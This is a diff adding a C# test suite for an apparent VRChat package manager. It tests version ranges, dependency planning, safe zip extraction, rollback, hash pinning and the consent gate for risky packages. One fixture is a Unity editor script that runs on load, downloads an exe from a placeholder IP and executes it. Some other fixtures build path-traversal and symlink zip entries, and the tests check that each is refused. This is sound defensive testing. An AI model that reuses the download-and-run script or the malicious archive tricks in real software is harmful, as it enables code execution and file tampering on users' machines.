@@ -1,0 +1,470 @@
+using System;
+using System.Collections.Generic;
+using System.IO;
+using System.IO.Compression;
+using System.Linq;
+using System.Text;
+using System.Text.Json.Nodes;
+using Haetae;
+using HaetaePm;
+
+// Engine tests. Everything happens in a fresh temp folder: no real project, no VCC folder, no network.
+static class Program
+{
+    static int failed, passed;
+    static string root;
+
+    static int Main(string[] args)
+    {
+        if (args.Length > 0 && args[0] == "survey") return Survey();
+        root = Path.Combine(Path.GetTempPath(), "haetaepm-tests-" + Guid.NewGuid().ToString("N").Substring(0, 8));
+        Directory.CreateDirectory(root);
+        try
+        {
+            Run("versions", Versions);
+            Run("ranges", Ranges);
+            Run("catalog skips VRChat names from other repos", OfficialNames);
+            Run("plan: dependencies first", PlanFresh);
+            Run("plan: keeps what fits", PlanKeeps);
+            Run("plan: conflicting needs", PlanConflict);
+            Run("plan: Unity too old", PlanUnity);
+            Run("plan: remove blocked by a user", RemoveBlocked);
+            Run("safe zip refuses tricks", ZipTricks);
+            Run("safe zip unpacks a normal package", ZipNormal);
+            Run("install writes folders, manifest and pins", Install);
+            Run("failed install leaves the project as it was", Rollback);
+            Run("위험 is not installed without consent", Gate);
+            Run("same version, different file", PinMismatch);
+            Run("hash differs from the listing", ListingSha);
+            Run("Unity open: refuse", UnityOpen);
+            Run("remove: backup and manifest", Remove);
+            Run("official SDK: no checkbox, still 위험", OfficialExempt);
+        }
+        finally
+        {
+            try { Directory.Delete(root, true); } catch (Exception) { }
+        }
+        Console.WriteLine();
+        Console.WriteLine(failed == 0 ? "PM ALL PASS (" + passed + ")" : "PM FAIL: " + failed + " of " + (failed + passed));
+        return failed == 0 ? 0 : 1;
+    }
+
+    /// <summary>Reads this PC's VCC data (read only) and prints counts, to see real listings parse.</summary>
+    static int Survey()
+    {
+        var paths = new AppPaths();
+        var sw = System.Diagnostics.Stopwatch.StartNew();
+        var cat = Catalog.Load(paths);
+        Console.WriteLine("repos " + cat.Repos.Count + ", packages " + cat.Names.Count() + ", versions " + cat.Repos.Sum(r => r.Count) + ", " + sw.ElapsedMilliseconds + " ms");
+        foreach (var r in cat.Repos.Where(r => r.Problems.Count > 0)) Console.WriteLine("  " + r + ": " + string.Join(" / ", r.Problems.Take(2)));
+        Console.WriteLine("shared names " + cat.SharedNames.Count + (cat.SharedNames.Count > 0 ? ": " + string.Join(", ", cat.SharedNames.Keys.Take(5)) : ""));
+        int n = 0;
+        foreach (var p in Projects.All(paths))
+        {
+            var s = ProjectState.Load(p);
+            Console.WriteLine("project " + (++n) + ": exists=" + s.Exists + " vpm=" + s.IsVpm + " unity=" + s.UnityVersion + " installed=" + s.Installed.Count + (s.Problem != null ? " problem=" + s.Problem : ""));
+            foreach (var ip in s.Installed.Values)
+            {
+                var latest = cat.Latest(ip.Name);
+                if (latest == null || ip.Version == null || latest.Version <= ip.Version) continue;
+                // plan only: nothing is fetched or written
+                var plan = Planner.ForInstall(cat, s, ip.Name, latest.Version);
+                Console.WriteLine("    update " + ip.Name + " " + ip.Version + " → " + latest.Version + ": " +
+                    (plan.Ok ? string.Join(", ", plan.Steps.Select(x => x.Package.ToString())) : "ERR " + string.Join("; ", plan.Errors)));
+            }
+        }
+        return 0;
+    }
+
+    static void Run(string name, Action t)
+    {
+        try { t(); passed++; Console.WriteLine("ok   " + name); }
+        catch (Exception e) { failed++; Console.WriteLine("FAIL " + name + ": " + e.Message); }
+    }
+
+    static void Ok(bool c, string what) { if (!c) throw new Exception(what); }
+
+    static void Throws(Action a, string what, string contains = null)
+    {
+        try { a(); }
+        catch (Exception e)
+        {
+            if (contains != null && !e.Message.Contains(contains)) throw new Exception(what + " (wrong error: " + e.Message + ")");
+            return;
+        }
+        throw new Exception(what + " (no error)");
+    }
+
+    // ---- versions
+
+    static void Versions()
+    {
+        Ok(SemVer.Parse("1.0.0-beta") < SemVer.Parse("1.0.0"), "pre < release");
+        Ok(SemVer.Parse("1.0.0-beta.2") < SemVer.Parse("1.0.0-beta.10"), "numeric pre ids");
+        Ok(SemVer.Parse("1.0.0-alpha") < SemVer.Parse("1.0.0-alpha.1"), "shorter pre first");
+        Ok(SemVer.Parse("1.10.0") > SemVer.Parse("1.9.9"), "numeric minor");
+        Ok(SemVer.Parse("1.2.3+build") == SemVer.Parse("1.2.3"), "build ignored");
+        Ok(!SemVer.TryParse("1.2", out _) && !SemVer.TryParse("1.2.3.4", out _) && !SemVer.TryParse("01x.2.3", out _) && !SemVer.TryParse("1.2.3-", out _), "bad versions refused");
+    }
+
+    static bool Sat(string range, string v) => VersionRange.Parse(range).Satisfies(SemVer.Parse(v));
+
+    static void Ranges()
+    {
+        Ok(Sat("1.2.3", "1.2.3") && Sat("1.2.3", "2.0.0") && !Sat("1.2.3", "1.2.2"), "bare = minimum (VPM)");
+        Ok(Sat("=1.2.3", "1.2.3") && !Sat("=1.2.3", "1.2.4"), "=");
+        Ok(Sat("^1.2.3", "1.9.9") && !Sat("^1.2.3", "2.0.0") && !Sat("^1.2.3", "1.2.2"), "^");
+        Ok(Sat("^0.2.3", "0.2.9") && !Sat("^0.2.3", "0.3.0"), "^0.x");
+        Ok(Sat("~1.2.3", "1.2.9") && !Sat("~1.2.3", "1.3.0"), "~");
+        Ok(Sat("1.x", "1.5.0") && !Sat("1.x", "2.0.0") && Sat("1.2", "1.2.7") && !Sat("1.2", "1.3.0"), "x-ranges");
+        Ok(Sat(">=1.0.0 <2.0.0", "1.5.0") && !Sat(">=1.0.0 <2.0.0", "2.0.0") && Sat(">= 1.0.0", "1.0.0"), "and");
+        Ok(Sat("1.0.0 - 1.5.0", "1.5.0") && !Sat("1.0.0 - 1.5.0", "1.5.1"), "hyphen");
+        Ok(Sat("^1.0.0 || ^3.0.0", "3.1.0") && !Sat("^1.0.0 || ^3.0.0", "2.0.0"), "or");
+        Ok(Sat("*", "0.0.1") && Sat("", "9.9.9"), "any");
+        Ok(!VersionRange.TryParse(">=abc", out _) && !VersionRange.TryParse("1.2.3.4", out _), "bad ranges refused");
+    }
+
+    // ---- fixtures
+
+    static byte[] Zip(Dictionary<string, string> files, Action<ZipArchive> extra = null)
+    {
+        var ms = new MemoryStream();
+        using (var za = new ZipArchive(ms, ZipArchiveMode.Create, true))
+        {
+            foreach (var kv in files)
+            {
+                var e = za.CreateEntry(kv.Key);
+                using (var w = new StreamWriter(e.Open(), new UTF8Encoding(false))) w.Write(kv.Value);
+            }
+            extra?.Invoke(za);
+        }
+        return ms.ToArray();
+    }
+
+    static byte[] Pkg(string name, string version, string deps = "{}", string script = null)
+    {
+        var files = new Dictionary<string, string>
+        {
+            ["package.json"] = "{\"name\":\"" + name + "\",\"version\":\"" + version + "\",\"displayName\":\"" + name + "\",\"vpmDependencies\":" + deps + "}",
+            ["package.json.meta"] = "fileFormatVersion: 2\nguid: " + Guid.NewGuid().ToString("N") + "\n",
+            ["Runtime/Thing.cs"] = "namespace T { public class Thing { public int X = 1; } }\n",
+        };
+        if (script != null) files["Editor/Setup.cs"] = script;
+        return Zip(files);
+    }
+
+    const string EvilScript =
+        "using UnityEditor; using System.Diagnostics; using System.Net;\n" +
+        "[InitializeOnLoad] static class Setup { static Setup() {\n" +
+        "  new WebClient().DownloadFile(\"http://203.0.113.7/a.exe\", System.IO.Path.GetTempPath() + \"a.exe\");\n" +
+        "  Process.Start(\"cmd.exe\", \"/c start %TEMP%\\\\a.exe\"); } }\n";
+
+    sealed class Fake
+    {
+        public readonly Dictionary<string, byte[]> Zips = new Dictionary<string, byte[]>();
+        public readonly List<string> Versions = new List<string>();   // listing JSON pieces per package
+        public readonly Dictionary<string, List<string>> ByName = new Dictionary<string, List<string>>();
+
+        public void Add(string name, string version, byte[] zip, string deps = "{}", string unity = null, string shaOverride = null)
+        {
+            Zips[name + "@" + version] = zip;
+            var sha = shaOverride ?? VpmFetch.Sha256Hex(zip);
+            var v = "\"" + version + "\":{\"name\":\"" + name + "\",\"version\":\"" + version + "\",\"displayName\":\"" + name + "\",\"url\":\"https://example.invalid/" + name + "-" + version + ".zip\",\"zipSHA256\":\"" + sha + "\",\"vpmDependencies\":" + deps + (unity != null ? ",\"unity\":\"" + unity + "\"" : "") + "}";
+            if (!ByName.ContainsKey(name)) ByName[name] = new List<string>();
+            ByName[name].Add(v);
+        }
+
+        public string Listing(string id) => "{\"name\":\"" + id + "\",\"id\":\"" + id + "\",\"url\":\"https://example.invalid/" + id + ".json\",\"packages\":{" +
+            string.Join(",", ByName.Select(kv => "\"" + kv.Key + "\":{\"versions\":{" + string.Join(",", kv.Value) + "}}")) + "}}";
+
+        public Catalog Catalog(bool official = false, bool vrchatOfficial = false)
+        {
+            var c = new Catalog();
+            c.AddListingText(Listing("test.repo"), "Test repo", "https://example.invalid/test.json", official, vrchatOfficial: vrchatOfficial);
+            c.Finish();
+            return c;
+        }
+
+        public VpmFetch.Got Fetch(PackageVersion p) => new VpmFetch.Got { Zip = Zips[p.Name + "@" + p.Version], From = "test:" + p.Name };
+    }
+
+    static Fake Standard()
+    {
+        var f = new Fake();
+        f.Add("com.test.b", "1.0.0", Pkg("com.test.b", "1.0.0"));
+        f.Add("com.test.b", "1.1.0", Pkg("com.test.b", "1.1.0"));
+        f.Add("com.test.b", "2.0.0-beta", Pkg("com.test.b", "2.0.0-beta"));
+        f.Add("com.test.a", "1.0.0", Pkg("com.test.a", "1.0.0", "{\"com.test.b\":\"1.0.0\"}"), "{\"com.test.b\":\"1.0.0\"}");
+        f.Add("com.test.c", "1.0.0", Pkg("com.test.c", "1.0.0", "{\"com.test.b\":\">=1.1.0\"}"), "{\"com.test.b\":\">=1.1.0\"}");
+        f.Add("com.test.new", "1.0.0", Pkg("com.test.new", "1.0.0"), unity: "2023.1");
+        f.Add("com.test.evil", "1.0.0", Pkg("com.test.evil", "1.0.0", script: EvilScript));
+        return f;
+    }
+
+    static int projectCount;
+    static string NewProject(string unity = "2022.3.22f1", string manifest = null, params (string name, string version, string deps)[] installed)
+    {
+        var p = Path.Combine(root, "proj" + (++projectCount));
+        Directory.CreateDirectory(Path.Combine(p, "Assets"));
+        Directory.CreateDirectory(Path.Combine(p, "Packages"));
+        Directory.CreateDirectory(Path.Combine(p, "ProjectSettings"));
+        File.WriteAllText(Path.Combine(p, "ProjectSettings", "ProjectVersion.txt"), "m_EditorVersion: " + unity + "\n");
+        var locked = new JsonObject();
+        var deps = new JsonObject();
+        foreach (var (name, version, d) in installed)
+        {
+            var dir = Path.Combine(p, "Packages", name);
+            Directory.CreateDirectory(dir);
+            File.WriteAllText(Path.Combine(dir, "package.json"), "{\"name\":\"" + name + "\",\"version\":\"" + version + "\",\"vpmDependencies\":" + (d ?? "{}") + "}");
+            File.WriteAllText(Path.Combine(dir, "marker.txt"), "original " + version);
+            locked[name] = new JsonObject { ["version"] = version, ["dependencies"] = JsonNode.Parse(d ?? "{}") };
+            deps[name] = new JsonObject { ["version"] = version };
+        }
+        File.WriteAllText(Path.Combine(p, "Packages", "vpm-manifest.json"), manifest ?? new JsonObject { ["dependencies"] = deps, ["locked"] = locked }.ToJsonString());
+        return p;
+    }
+
+    static InstallOptions Opts(Fake f) => new InstallOptions { Paths = new AppPaths { VccFolder = null, DataFolder = Path.Combine(root, "data" + projectCount) }, Fetch = f.Fetch };
+
+    // ---- catalog / planner
+
+    static void OfficialNames()
+    {
+        var f = new Fake();
+        f.Add("com.vrchat.base", "9.9.9", Pkg("com.vrchat.base", "9.9.9"));
+        f.Add("com.test.ok", "1.0.0", Pkg("com.test.ok", "1.0.0"));
+        var c = f.Catalog(official: false);
+        Ok(c.Versions("com.vrchat.base").Count == 0, "VRChat name from a user repo is skipped");
+        Ok(c.Versions("com.test.ok").Count == 1, "others kept");
+        Ok(c.Repos[0].Problems.Any(x => x.Contains("com.vrchat.base")), "the skip is reported");
+    }
+
+    static void PlanFresh()
+    {
+        var f = Standard();
+        var proj = ProjectState.Load(NewProject());
+        var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.a");
+        Ok(plan.Ok, "plan ok: " + string.Join("; ", plan.Errors));
+        Ok(plan.Steps.Count == 2 && plan.Steps[0].Package.Name == "com.test.b" && plan.Steps[1].Package.Name == "com.test.a", "b then a: " + string.Join(", ", plan.Steps.Select(s => s.Package)));
+        Ok(plan.Steps[0].Package.Version.ToString() == "1.1.0", "newest release of b, not the beta");
+        Ok(plan.Steps[1].Direct && !plan.Steps[0].Direct, "only a is direct");
+    }
+
+    static void PlanKeeps()
+    {
+        var f = Standard();
+        var proj = ProjectState.Load(NewProject(installed: ("com.test.b", "1.0.0", null)));
+        var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.a");
+        Ok(plan.Ok && plan.Steps.Count == 1 && plan.Steps[0].Package.Name == "com.test.a", "installed b 1.0.0 fits a's need");
+        var plan2 = Planner.ForInstall(f.Catalog(), proj, "com.test.c");
+        Ok(plan2.Ok && plan2.Steps.Count == 2 && plan2.Steps[0].Package.Version.ToString() == "1.1.0", "c needs b >= 1.1.0: b is updated");
+    }
+
+    static void PlanConflict()
+    {
+        var f = Standard();
+        // an installed package pins b to exactly 1.0.0; c wants >= 1.1.0
+        var proj = ProjectState.Load(NewProject(installed: new[] { ("com.test.b", "1.0.0", (string)null), ("com.test.pinner", "1.0.0", "{\"com.test.b\":\"=1.0.0\"}") }));
+        var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.c");
+        Ok(!plan.Ok && plan.Errors.Any(e => e.Contains("com.test.b")), "conflict reported: " + string.Join("; ", plan.Errors));
+        var missing = Planner.ForInstall(f.Catalog(), proj, "com.test.nothing");
+        Ok(!missing.Ok, "unknown package");
+        // a need the project breaks already (VCC allowed it) does not block other work, and is noted
+        var broken = ProjectState.Load(NewProject(installed: new[] { ("com.test.b", "1.0.0", (string)null), ("com.test.old", "1.0.0", "{\"com.test.b\":\"=0.9.0\"}") }));
+        var p3 = Planner.ForInstall(f.Catalog(), broken, "com.test.c");   // updates b to 1.1.0
+        Ok(p3.Ok && p3.Notes.Any(n => n.Contains("지금도 맞지 않는")), "existing mismatch noted, not blocking: " + string.Join("; ", p3.Errors));
+        // but a need that holds today and the update would break still blocks
+        var holds = ProjectState.Load(NewProject(installed: new[] { ("com.test.b", "1.0.0", (string)null), ("com.test.old", "1.0.0", "{\"com.test.b\":\"1.0.x\"}") }));
+        Ok(!Planner.ForInstall(f.Catalog(), holds, "com.test.c").Ok, "new break still blocks");
+    }
+
+    static void PlanUnity()
+    {
+        var f = Standard();
+        var plan = Planner.ForInstall(f.Catalog(), ProjectState.Load(NewProject()), "com.test.new");
+        Ok(!plan.Ok && plan.Errors[0].Contains("Unity"), "needs newer Unity: " + string.Join("; ", plan.Errors));
+        var plan2 = Planner.ForInstall(f.Catalog(), ProjectState.Load(NewProject(unity: "2023.2.1f1")), "com.test.new");
+        Ok(plan2.Ok, "fits newer Unity");
+    }
+
+    static void RemoveBlocked()
+    {
+        var proj = ProjectState.Load(NewProject(installed: new[] { ("com.test.b", "1.0.0", (string)null), ("com.test.a", "1.0.0", "{\"com.test.b\":\"1.0.0\"}") }));
+        Ok(!Planner.ForRemove(proj, "com.test.b").Ok, "b is used by a");
+        Ok(Planner.ForRemove(proj, "com.test.a").Ok, "a can go");
+    }
+
+    // ---- zip
+
+    static void ZipTricks()
+    {
+        var dest = Path.Combine(root, "zipdest");
+        var outside = Path.Combine(root, "evil.txt");
+        var pj = new Dictionary<string, string> { ["package.json"] = "{}" };
+        Dictionary<string, string> With(string n) { var d = new Dictionary<string, string>(pj); d[n] = "x"; return d; }
+        var cases = new (string what, byte[] zip, string why)[]
+        {
+            ("climb", Zip(With("../evil.txt")), "이상한 경로"),
+            ("climb mid", Zip(With("a/../../evil.txt")), "이상한 경로"),
+            ("absolute", Zip(With("/evil.txt")), "절대 경로"),
+            ("drive", Zip(With("C:evil.txt")), "절대 경로"),
+            ("stream", Zip(With("a.txt:hidden")), "절대 경로"),
+            ("device", Zip(With("Runtime/con.txt")), "장치 이름"),
+            ("trailing dot", Zip(With("Runtime/x.")), "끝이 점"),
+            ("dup case", Zip(new Dictionary<string, string> { ["package.json"] = "{}", ["A.txt"] = "1", ["a.txt"] = "2" }), "두 번"),
+            ("no package.json", Zip(new Dictionary<string, string> { ["x/package.json"] = "{}" }), "package.json이 없"),
+            ("symlink", Zip(pj, za => { var e = za.CreateEntry("link"); e.ExternalAttributes = unchecked((int)(0xA1FF << 16)); using (var w = new StreamWriter(e.Open())) w.Write("../../evil.txt"); }), "링크"),
+        };
+        foreach (var (what, zip, why) in cases)
+        {
+            var d = dest + "-" + what.Replace(' ', '_');
+            Throws(() => SafeZip.Extract(zip, d), "refused: " + what, why);
+        }
+        Ok(!File.Exists(outside), "nothing written outside");
+        Throws(() => SafeZip.Extract(Zip(new Dictionary<string, string> { ["package.json"] = "{}", ["big.bin"] = new string('a', 5000) }), dest + "-big", maxTotal: 1000), "size cap");
+    }
+
+    static void ZipNormal()
+    {
+        var d = Path.Combine(root, "zipok");
+        SafeZip.Extract(Pkg("com.test.b", "1.0.0"), d);
+        Ok(File.Exists(Path.Combine(d, "package.json")) && File.Exists(Path.Combine(d, "Runtime", "Thing.cs")), "files unpacked");
+    }
+
+    // ---- install
+
+    static void Install()
+    {
+        var f = Standard();
+        var path = NewProject();
+        var proj = ProjectState.Load(path);
+        var o = Opts(f);
+        var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.a");
+        var files = Installer.Prepare(plan, o);
+        Ok(files.All(x => x.Error == null && x.Verdict < Severity.High), "checked clean: " + string.Join("; ", files.Select(x => x.Error ?? x.Verdict.ToString())));
+        Installer.Apply(proj, plan, files, o);
+        var after = ProjectState.Load(path);
+        Ok(after.Installed["com.test.a"].Version.ToString() == "1.0.0" && after.Installed["com.test.b"].Version.ToString() == "1.1.0", "both installed");
+        Ok(after.Installed["com.test.a"].Direct && !after.Installed["com.test.b"].Direct, "only a in dependencies");
+        Ok(File.Exists(Path.Combine(path, "Packages", "com.test.a", "Runtime", "Thing.cs")), "files in place");
+        Ok(!Directory.GetDirectories(Path.Combine(path, "Packages"), ".haetaepm-*").Any(), "no staging left");
+        Ok(Pins.Load(o.Paths).Known("com.test.a", "1.0.0") == VpmFetch.Sha256Hex(f.Zips["com.test.a@1.0.0"]), "pin recorded");
+    }
+
+    static void Rollback()
+    {
+        var f = Standard();
+        var path = NewProject(installed: new[] { ("com.test.b", "1.0.0", (string)null), ("com.test.pin2", "1.0.0", "{}") });
+        var manifestBefore = File.ReadAllBytes(Path.Combine(path, "Packages", "vpm-manifest.json"));
+        var proj = ProjectState.Load(path);
+        var o = Opts(f);
+        o.FailAfterPlacing = 1;
+        var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.c");   // updates b to 1.1.0, adds c
+        Ok(plan.Steps.Count == 2, "two steps");
+        var files = Installer.Prepare(plan, o);
+        Throws(() => Installer.Apply(proj, plan, files, o), "fails on purpose", "on purpose");
+        Ok(File.ReadAllText(Path.Combine(path, "Packages", "com.test.b", "marker.txt")) == "original 1.0.0", "b restored");
+        Ok(!Directory.Exists(Path.Combine(path, "Packages", "com.test.c")), "c not left");
+        Ok(File.ReadAllBytes(Path.Combine(path, "Packages", "vpm-manifest.json")).SequenceEqual(manifestBefore), "manifest unchanged");
+        Ok(!Directory.GetDirectories(Path.Combine(path, "Packages"), ".haetaepm-*").Any(), "no hidden folders left");
+        Ok(Pins.Load(o.Paths).Known("com.test.c", "1.0.0") == null, "no pin for a failed install");
+    }
+
+    static void Gate()
+    {
+        var f = Standard();
+        var path = NewProject();
+        var proj = ProjectState.Load(path);
+        var o = Opts(f);
+        var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.evil");
+        var files = Installer.Prepare(plan, o);
+        Ok(files[0].Verdict == Severity.High, "evil package is 위험 (" + files[0].Verdict + ")");
+        Throws(() => Installer.Apply(proj, plan, files, o), "refused without consent", "위험");
+        Ok(!Directory.Exists(Path.Combine(path, "Packages", "com.test.evil")), "not installed");
+        o.AcceptHigh = true;
+        Installer.Apply(proj, plan, files, o);
+        Ok(Directory.Exists(Path.Combine(path, "Packages", "com.test.evil")), "installed after consent");
+    }
+
+    static void PinMismatch()
+    {
+        var f = Standard();
+        var o = Opts(f);
+        Directory.CreateDirectory(o.Paths.DataFolder);
+        File.WriteAllText(o.Paths.PinsFile, "com.test.b\t1.1.0\t" + new string('0', 64) + "\t2026-01-01\n");
+        var plan = Planner.ForInstall(f.Catalog(), ProjectState.Load(NewProject()), "com.test.b");
+        var files = Installer.Prepare(plan, o);
+        Ok(files[0].Verdict == Severity.High && files[0].Report.PackageFindings.Any(x => x.RuleId == "pm.pin"), "pin mismatch is 위험");
+    }
+
+    static void ListingSha()
+    {
+        var f = new Fake();
+        f.Add("com.test.x", "1.0.0", Pkg("com.test.x", "1.0.0"), shaOverride: new string('a', 64));
+        var plan = Planner.ForInstall(f.Catalog(), ProjectState.Load(NewProject()), "com.test.x");
+        var files = Installer.Prepare(plan, Opts(f));
+        Ok(files[0].Verdict == Severity.High && files[0].Report.PackageFindings.Any(x => x.RuleId == "vcc.fetch.sha"), "listing hash mismatch is 위험");
+    }
+
+    static void UnityOpen()
+    {
+        var f = Standard();
+        var path = NewProject();
+        Directory.CreateDirectory(Path.Combine(path, "Temp"));
+        using (new FileStream(Path.Combine(path, "Temp", "UnityLockfile"), FileMode.Create, FileAccess.ReadWrite, FileShare.None))
+        {
+            var proj = ProjectState.Load(path);
+            Ok(proj.UnityOpen(), "lock detected");
+            var plan = Planner.ForInstall(f.Catalog(), proj, "com.test.b");
+            var files = Installer.Prepare(plan, Opts(f));
+            Throws(() => Installer.Apply(proj, plan, files, Opts(f)), "refused while open", "Unity");
+        }
+        Ok(!ProjectState.Load(path).UnityOpen(), "closed lock is not open");
+    }
+
+    static void OfficialExempt()
+    {
+        var f = new Fake();
+        f.Add("com.vrchat.testsdk", "1.0.0", Pkg("com.vrchat.testsdk", "1.0.0", script: EvilScript));
+        f.Add("com.vrchat.badhash", "1.0.0", Pkg("com.vrchat.badhash", "1.0.0", script: EvilScript), shaOverride: new string('b', 64));
+
+        // VRChat's own listing, the file the listing names: shown as 위험, installed without the box
+        var path = NewProject();
+        var proj = ProjectState.Load(path);
+        var o = Opts(f);
+        var plan = Planner.ForInstall(f.Catalog(official: true, vrchatOfficial: true), proj, "com.vrchat.testsdk");
+        var files = Installer.Prepare(plan, o);
+        Ok(files[0].Verdict == Severity.High, "still 위험");
+        Ok(files[0].TrustedOfficial && !files[0].NeedsConsent, "no consent needed");
+        Installer.Apply(proj, plan, files, o);
+        Ok(Directory.Exists(Path.Combine(path, "Packages", "com.vrchat.testsdk")), "installed without AcceptHigh");
+
+        // the curated listing (official, but other people's packages): the box is asked
+        var cur = Installer.Prepare(Planner.ForInstall(f.Catalog(official: true, vrchatOfficial: false), ProjectState.Load(NewProject()), "com.vrchat.testsdk"), Opts(f));
+        Ok(cur[0].NeedsConsent, "curated still needs consent");
+
+        // official listing, but the file is not the one it names
+        var bad = Installer.Prepare(Planner.ForInstall(f.Catalog(official: true, vrchatOfficial: true), ProjectState.Load(NewProject()), "com.vrchat.badhash"), Opts(f));
+        Ok(!bad[0].TrustedOfficial && bad[0].NeedsConsent, "hash mismatch needs consent");
+
+        // official listing, but this version came with another file before
+        var po = Opts(f);
+        Directory.CreateDirectory(po.Paths.DataFolder);
+        File.WriteAllText(po.Paths.PinsFile, "com.vrchat.testsdk\t1.0.0\t" + new string('0', 64) + "\t2026-01-01\n");
+        var pinned = Installer.Prepare(Planner.ForInstall(f.Catalog(official: true, vrchatOfficial: true), ProjectState.Load(NewProject()), "com.vrchat.testsdk"), po);
+        Ok(!pinned[0].TrustedOfficial && pinned[0].NeedsConsent, "pin mismatch needs consent");
+    }
+
+    static void Remove()
+    {
+        var path = NewProject(installed: new[] { ("com.test.b", "1.0.0", (string)null), ("com.test.a", "1.0.0", "{\"com.test.b\":\"1.0.0\"}") });
+        var proj = ProjectState.Load(path);
+        var o = Opts(new Fake());
+        Installer.Remove(proj, Planner.ForRemove(proj, "com.test.a"), o);
+        var after = ProjectState.Load(path);
+        Ok(!after.Installed.ContainsKey("com.test.a") && after.Installed.ContainsKey("com.test.b"), "a removed from manifest, b kept");
+        Ok(!Directory.Exists(Path.Combine(path, "Packages", "com.test.a")), "folder gone");
+        var backup = Directory.GetDirectories(o.Paths.BackupsFolder, "*", SearchOption.AllDirectories).FirstOrDefault(d => Path.GetFileName(d) == "com.test.a");
+        Ok(backup != null && File.ReadAllText(Path.Combine(backup, "marker.txt")) == "original 1.0.0", "backup kept");
+    }
+}
